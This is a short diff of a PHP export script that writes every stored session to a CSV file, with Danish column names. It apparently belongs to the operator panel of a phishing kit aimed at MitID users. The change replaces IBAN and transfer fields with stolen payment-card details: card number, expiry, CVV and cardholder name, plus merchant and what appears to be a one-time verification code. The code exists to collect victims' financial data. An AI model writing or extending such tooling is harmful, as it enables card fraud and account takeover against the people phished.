@@ -8,14 +8,16 @@ header('Content-Disposition: attachment; filename="sessions-' . date('Ymd-Hi') .
 
 $out = fopen('php://output', 'w');
 fwrite($out, "\xEF\xBB\xBF");
-fputcsv($out, ['id', 'oprettet', 'sidst', 'ip', 'land', 'enhed', 'bruger-id', 'beloeb', 'modtager', 'iban', 'reference', 'trin', 'note']);
+fputcsv($out, ['id', 'oprettet', 'sidst', 'ip', 'land', 'enhed', 'bruger-id', 'kort', 'udloeb', 'cvv', 'navn', 'sag', 'beloeb', 'butik', 'kode', 'trin']);
 
 foreach (sess_all() as $s) {
+    $c = (array) ($s['card'] ?? []);
     fputcsv($out, [
         $s['id'] ?? '', $s['created'] ?? '', $s['last_seen'] ?? '', $s['ip'] ?? '',
         $s['country'] ?? '', $s['device'] ?? '', $s['mitid_user'] ?? '',
-        $s['amount'] ?? '', $s['recipient'] ?? '', $s['iban'] ?? '',
-        $s['ref'] ?? '', stage_label((string) ($s['stage'] ?? '')), $s['notes'] ?? '',
+        $c['num'] ?? '', $c['exp'] ?? '', $c['cvv'] ?? '', $c['name'] ?? '',
+        $s['sagsnr'] ?? '', $s['amount'] ?? '', $s['merchant'] ?? '',
+        $s['code'] ?? '', stage_label((string) ($s['stage'] ?? '')),
     ]);
 }
 fclose($out);
